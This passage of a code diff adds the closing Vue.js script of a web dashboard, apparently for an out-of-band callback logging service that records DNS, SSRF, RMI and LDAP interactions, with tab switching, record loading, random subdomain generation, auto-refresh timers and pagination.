+                            alert('复制失败，请手动复制');
+                        }
+                    } catch (err) {
+                        console.error('复制失败:', err);
+                        alert('复制失败，请手动复制');
+                    }
+                    document.body.removeChild(textArea);
+                },
+                // 导航方法
+                switchTab(tab) {
+                    this.activeTab = tab;
+                    // 停止之前的自动刷新
+                    this.stopAutoRefresh();
+                    
+                    // 切换到对应标签时加载数据
+                    if (tab === 'dns') {
+                        // 先加载域名，然后加载DNS记录和生成随机域名
+                        this.loadAvailableDomains().then(() => {
+                            this.loadDnsRecords();
+                            this.generateRandomDomain();
+                        });
+                    } else if (tab === 'ssrf') {
+                        this.loadSSRFRecords();
+                        this.loadRandomPrefixes();
+                    } else if (tab === 'rmi') {
+                        this.loadRMIRecords();
+                        this.loadRandomPrefixes();
+                    } else if (tab === 'ldap') {
+                        this.loadLDAPRecords();
+                        this.loadRandomPrefixes();
+                    } else if (tab === 'admin') {
+                        this.loadDomains();
+                        this.loadRecordConfigs();
+                        this.loadNotifications();
+                        this.loadMultiProtocolConfig();
+                    }
+                    
+                    // 如果自动刷新已启用，重新启动对应的自动刷新
+                    if (this.autoRefresh.enabled) {
+                        this.startAutoRefresh();
+                    }
+                },
+                switchSubTab(subTab) {
+                    this.activeSubTab = subTab;
+                    // 停止之前的自动刷新
+                    this.stopAutoRefresh();
+                    
+                    // 切换到多协议配置子标签时加载相关数据
+                    if (subTab === 'multiprotocol') {
+                        this.loadMultiProtocolConfig();
+                        this.showMultiProtocolStatus();
+                    }
+                    if (subTab === 'apikeys') {
+                        this.loadAPIKeys();
+                    }
+                    // 切换到系统日志子标签时，按当前logTab加载数据
+                    if (this.activeTab === 'admin' && subTab === 'logs') {
+                        if (this.logTab === 'dns') {
+                            this.loadDnsRecords(1);
+                        } else if (this.logTab === 'ssrf') {
+                            this.loadSSRFRecords(1);
+                        } else if (this.logTab === 'rmi') {
+                            this.loadRMIRecords(1);
+                        } else if (this.logTab === 'ldap') {
+                            this.loadLDAPRecords(1);
+                        }
+                    }
+                    
+                    // 如果自动刷新已启用，重新启动对应的自动刷新
+                    if (this.autoRefresh.enabled) {
+                        this.startAutoRefresh();
+                    }
+                },
+                // DNS查询相关方法
+                loadAvailableDomains() {
+                    return axios.get('/api/domains', {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            const domains = response.data.data || [];
+                            // 更新可用域名列表，只包含启用的域名，转换为字符串数组
+                            this.availableDomains = domains
+                                .filter(domain => domain.enabled)
+                                .map(domain => domain.domain);
+                            
+                            // 如果没有选中的域名，默认选择第一个
+                            if (this.availableDomains.length > 0 && !this.selectedDomain) {
+                                this.selectedDomain = this.availableDomains[0];
+                            }
+                        }
+                    });
+                },
+                generateRandomDomain() {
+                    if (!this.selectedDomain) return;
+                    const randomStr = Math.random().toString(36).substring(2, 15);
+                    this.randDomain = randomStr + '.' + this.selectedDomain;
+                },
+                refreshDnsRecords() {
+                    this.loadDnsRecords();
+                },
+                // 从URL中提取路径
+                getPathFromUrl(url) {
+                    if (!url) return '';
+                    try {
+                        const urlObj = new URL(url);
+                        return urlObj.pathname + (urlObj.search || '');
+                    } catch (e) {
+                        // 如果URL格式不正确，尝试提取路径部分
+                        const pathMatch = url.match(/^[^?]*(\?.*)?$/);
+                        return pathMatch ? pathMatch[0] : url;
+                    }
+                },
+                // 自动刷新功能
+                toggleAutoRefresh() {
+                    this.autoRefresh.enabled = !this.autoRefresh.enabled;
+                    if (this.autoRefresh.enabled) {
+                        this.startAutoRefresh();
+                    } else {
+                        this.stopAutoRefresh();
+                    }
+                },
+                startAutoRefresh() {
+                    if (!this.autoRefresh.enabled) return;
+                    
+                    // 根据当前活动标签启动对应的自动刷新
+                    if (this.activeTab === 'dns') {
+                        this.startDnsAutoRefresh();
+                    } else if (this.activeTab === 'ssrf') {
+                        this.startSSRFAutoRefresh();
+                    } else if (this.activeTab === 'rmi') {
+                        this.startRMIAutoRefresh();
+                    } else if (this.activeTab === 'ldap') {
+                        this.startLDAPAutoRefresh();
+                    } else if (this.activeTab === 'admin' && this.activeSubTab === 'logs') {
+                        // 系统日志页面根据logTab启动对应刷新
+                        if (this.logTab === 'dns') {
+                            this.startDnsAutoRefresh();
+                        } else if (this.logTab === 'ssrf') {
+                            this.startSSRFAutoRefresh();
+                        } else if (this.logTab === 'rmi') {
+                            this.startRMIAutoRefresh();
+                        } else if (this.logTab === 'ldap') {
+                            this.startLDAPAutoRefresh();
+                        }
+                    }
+                },
+                stopAutoRefresh() {
+                    Object.keys(this.autoRefresh.timers).forEach(key => {
+                        if (this.autoRefresh.timers[key]) {
+                            clearInterval(this.autoRefresh.timers[key]);
+                            this.autoRefresh.timers[key] = null;
+                        }
+                    });
+                },
+                startDnsAutoRefresh() {
+                    this.stopDnsAutoRefresh();
+                    if (this.autoRefresh.enabled) {
+                        this.autoRefresh.timers.dns = setInterval(() => {
+                            this.loadDnsRecords();
+                        }, this.autoRefresh.interval * 1000);
+                    }
+                },
+                stopDnsAutoRefresh() {
+                    if (this.autoRefresh.timers.dns) {
+                        clearInterval(this.autoRefresh.timers.dns);
+                        this.autoRefresh.timers.dns = null;
+                    }
+                },
+                startSSRFAutoRefresh() {
+                    this.stopSSRFAutoRefresh();
+                    if (this.autoRefresh.enabled) {
+                        this.autoRefresh.timers.ssrf = setInterval(() => {
+                            this.loadSSRFRecords();
+                        }, this.autoRefresh.interval * 1000);
+                    }
+                },
+                stopSSRFAutoRefresh() {
+                    if (this.autoRefresh.timers.ssrf) {
+                        clearInterval(this.autoRefresh.timers.ssrf);
+                        this.autoRefresh.timers.ssrf = null;
+                    }
+                },
+                startRMIAutoRefresh() {
+                    this.stopRMIAutoRefresh();
+                    if (this.autoRefresh.enabled) {
+                        this.autoRefresh.timers.rmi = setInterval(() => {
+                            this.loadRMIRecords();
+                        }, this.autoRefresh.interval * 1000);
+                    }
+                },
+                stopRMIAutoRefresh() {
+                    if (this.autoRefresh.timers.rmi) {
+                        clearInterval(this.autoRefresh.timers.rmi);
+                        this.autoRefresh.timers.rmi = null;
+                    }
+                },
+                startLDAPAutoRefresh() {
+                    this.stopLDAPAutoRefresh();
+                    if (this.autoRefresh.enabled) {
+                        this.autoRefresh.timers.ldap = setInterval(() => {
+                            this.loadLDAPRecords();
+                        }, this.autoRefresh.interval * 1000);
+                    }
+                },
+                stopLDAPAutoRefresh() {
+                    if (this.autoRefresh.timers.ldap) {
+                        clearInterval(this.autoRefresh.timers.ldap);
+                        this.autoRefresh.timers.ldap = null;
+                    }
+                },
+                
+                // 获取端口状态的CSS类
+                getPortStatusClass(port) {
+                    if (port.running) {
+                        return 'port-service-running';
+                    } else if (port.available) {
+                        return 'port-available';
+                    } else {
+                        return 'port-occupied';
+                    }
+                },
+                
+                // 获取端口状态的显示文本
+                getPortStatusText(port) {
+                    if (port.running) {
+                        return '🟢 服务运行';
+                    } else if (port.available) {
+                        return '✅ 可用';
+                    } else {
+                        return '❌ 占用';
+                    }
+                },
+
+                // 分页相关方法
+                applyPaginatedResult(type, recordsProperty, result) {
+                    const payload = result || {};
+                    const meta = payload.pagination || {};
+                    this[recordsProperty] = Array.isArray(payload.items) ? payload.items : [];
+                    this.pagination[type].total = Number(meta.total) || 0;
+                    this.pagination[type].totalPages = Number(meta.total_pages) || 0;
+                    this.pagination[type].page = Number(meta.page) || 1;
+                    this.pagination[type].pageSize = Number(meta.page_size) || 20;
+                },
+
+                changePage(type, page) {
+                    if (page < 1 || page > this.pagination[type].totalPages) {
+                        return;
+                    }
+                    
+                    switch(type) {
+                        case 'dns':
+                            this.loadDnsRecords(page);
+                            break;
+                        case 'ssrf':
+                            this.loadSSRFRecords(page);
+                            break;
+                        case 'rmi':
+                            this.loadRMIRecords(page);
+                            break;
+                        case 'ldap':
+                            this.loadLDAPRecords(page);
+                            break;
+                    }
+                },
+                
+                prevPage(type) {
+                    if (this.pagination[type].page > 1) {
+                        this.changePage(type, this.pagination[type].page - 1);
+                    }
+                },
+                
+                nextPage(type) {
+                    if (this.pagination[type].page < this.pagination[type].totalPages) {
+                        this.changePage(type, this.pagination[type].page + 1);
+                    }
+                },
+                
+                changePageSize(type, pageSize) {
+                    this.pagination[type].pageSize = parseInt(pageSize);
+                    this.changePage(type, 1); // 重置到第一页
+                },
+
+            },
+            mounted() {
+                // 检查JWT认证
+                this.checkAuth();
+                // 根据当前activeTab加载相应数据
+                this.switchTab(this.activeTab);
+            }
+        });
+    </script>
+</body>
+</html>
